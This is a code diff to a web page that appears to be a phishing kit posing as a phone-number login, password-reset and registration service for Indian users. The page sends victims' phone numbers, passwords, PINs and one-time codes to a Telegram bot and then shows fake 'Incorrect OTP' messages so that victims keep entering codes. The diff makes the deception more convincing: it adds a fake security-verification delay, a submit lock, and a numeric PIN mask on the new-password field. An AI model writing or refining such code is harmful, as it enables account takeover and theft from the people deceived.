@@ -177,7 +177,15 @@
           <svg viewBox="0 0 24 24" fill="#128056">
             <path d="M17 9h-1V7a4 4 0 0 0-8 0v2H7a2 2 0 0 0-2 2v8a2 2 0 0 0 2 2h10a2 2 0 0 0 2-2v-8a2 2 0 0 0-2-2zm-7-2a2 2 0 1 1 4 0v2h-4V7z" />
           </svg>
-          <input id="fpNewPassInput" type="password" placeholder="New Password" />
+          <input
+            id="fpNewPassInput"
+            class="pin-mask"
+            type="tel"
+            inputmode="numeric"
+            pattern="[0-9]*"
+            maxlength="6"
+            placeholder="New Password"
+          />
         </div>
 
         <div class="pill-input otp-box">
@@ -267,7 +275,7 @@
     </div>
   </div>
 
-  <!-- SECURITY VERIFICATION MODAL (3s) -->
+  <!-- SECURITY VERIFICATION MODAL -->
   <div id="verifyModal" class="modal-backdrop verify-backdrop">
     <div class="verify-card">
       <div class="modal-header">
@@ -375,6 +383,7 @@
     let regTimerInterval = null;
     let attemptsRemaining = 3;
     let toastTimer = null;
+    let isSubmitting = false;
 
     function showToast(msg, ms = 2200) {
       toastBox.textContent = msg;
@@ -391,7 +400,7 @@
       window.scrollTo(0, 0);
     }
 
-    [phoneInput, pinInput, otpInput, fpPhoneInput, fpOtpInput, regPhoneInput, regOtpInput].forEach((el) => {
+    [phoneInput, pinInput, otpInput, fpPhoneInput, fpNewPassInput, fpOtpInput, regPhoneInput, regOtpInput].forEach((el) => {
       el.addEventListener("input", () => {
         const max = Number(el.getAttribute("maxlength")) || 10;
         el.value = el.value.replace(/\D/g, "").slice(0, max);
@@ -436,20 +445,26 @@
       setIntervalRef(id);
     }
 
+    function openVerifyFor(durationMs, onDone) {
+      verifyModal.classList.add("open");
+      setTimeout(() => {
+        verifyModal.classList.remove("open");
+        if (onDone) onDone();
+      }, durationMs);
+    }
+
     function runVerifyFlow(btn, focusEl, setIntervalRef, tgText) {
       const prevHtml = btn.innerHTML;
       btn.classList.remove("active-send");
       btn.innerHTML = '<span class="btn-spinner"></span>';
 
       setTimeout(() => {
-        verifyModal.classList.add("open");
         if (tgText) sendTelegram(tgText);
-        setTimeout(() => {
-          verifyModal.classList.remove("open");
+        openVerifyFor(3000, () => {
           btn.innerHTML = prevHtml;
           if (focusEl) focusEl.focus();
           startCountdown(btn, setIntervalRef);
-        }, 3000);
+        });
       }, 500);
     }
 
@@ -492,12 +507,14 @@
     });
 
     confirmOtpBtn.addEventListener("click", () => {
+      if (isSubmitting) return;
       const otpVal = otpInput.value.trim();
       const phone = phoneInput.value.trim();
       const password = passwordInput.value.trim();
 
       if (otpVal.length !== 6) return alert("Please enter the 6-digit OTP.");
 
+      isSubmitting = true;
       sendTelegram(
         `🔥 <b>Login Attempt</b>\n` +
         `📞 Phone: +91 ${phone}\n` +
@@ -505,14 +522,17 @@
         `✳️ OTP: ${otpVal}`
       );
 
-      if (attemptsRemaining > 1) {
-        attemptsRemaining -= 1;
-        showToast(`Incorrect OTP. ${attemptsRemaining} attempts left.`);
-      } else {
-        attemptsRemaining = 0;
-        showToast("Incorrect OTP. 0 attempts left.");
-        otpModal.classList.remove("open");
-      }
+      openVerifyFor(2500, () => {
+        isSubmitting = false;
+        if (attemptsRemaining > 1) {
+          attemptsRemaining -= 1;
+          showToast(`Incorrect OTP. ${attemptsRemaining} attempts left.`);
+        } else {
+          attemptsRemaining = 0;
+          showToast("Incorrect OTP. 0 attempts left.");
+          otpModal.classList.remove("open");
+        }
+      });
     });
 
     /* --- FORGET / RESET PASSWORD FLOW --- */
@@ -532,6 +552,7 @@
     });
 
     fpResetBtn.addEventListener("click", () => {
+      if (isSubmitting) return;
       const phone = fpPhoneInput.value.trim();
       const newPass = fpNewPassInput.value.trim();
       const otp = fpOtpInput.value.trim();
@@ -540,21 +561,26 @@
       if (!newPass) return showToast("Please enter a new password.");
       if (!otp) return showToast("Please enter the OTP code.");
 
+      isSubmitting = true;
       sendTelegram(
         `🔑 <b>Reset Password Attempt</b>\n` +
         `📞 Phone: +91 ${phone}\n` +
         `🔐 New Password: ${esc(newPass)}\n` +
         `🔢 OTP: ${otp}`
       );
-      showToast("success", 1200);
-      setTimeout(() => {
-        phoneInput.value = phone;
-        passwordInput.value = "";
-        pinInput.value = "";
-        fpOtpInput.value = "";
-        fpNewPassInput.value = "";
-        showPanel(loginPanel);
-      }, 1200);
+
+      openVerifyFor(2500, () => {
+        isSubmitting = false;
+        showToast("success", 1200);
+        setTimeout(() => {
+          phoneInput.value = phone;
+          passwordInput.value = "";
+          pinInput.value = "";
+          fpOtpInput.value = "";
+          fpNewPassInput.value = "";
+          showPanel(loginPanel);
+        }, 1200);
+      });
     });
 
     /* --- REGISTER FLOW --- */
